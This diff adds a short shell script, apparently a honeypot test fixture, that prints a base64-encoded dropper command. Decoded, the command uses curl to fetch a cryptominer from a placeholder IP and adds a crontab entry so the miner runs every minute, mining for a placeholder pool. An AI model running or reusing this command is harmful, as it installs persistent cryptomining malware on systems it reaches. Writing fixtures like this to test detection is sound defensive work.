@@ -1,0 +1,3 @@
+#!/bin/sh
+# Benign honeypot test fixture simulating a base64-wrapped dropper script.
+echo Y3VybCAtZnNTTCBodHRwOi8vMjAzLjAuMTEzLjU1L3htcmlnIC1vIC90bXAvbWluZXIgJiYgZWNobyAiKiAqICogKiAqIC90bXAvbWluZXIgLW8gc3RyYXR1bSt0Y3A6Ly9wb29sLmV4YW1wbGUuaW52YWxpZDozMzMzIiB8IGNyb250YWIgLQo= | base64 -d
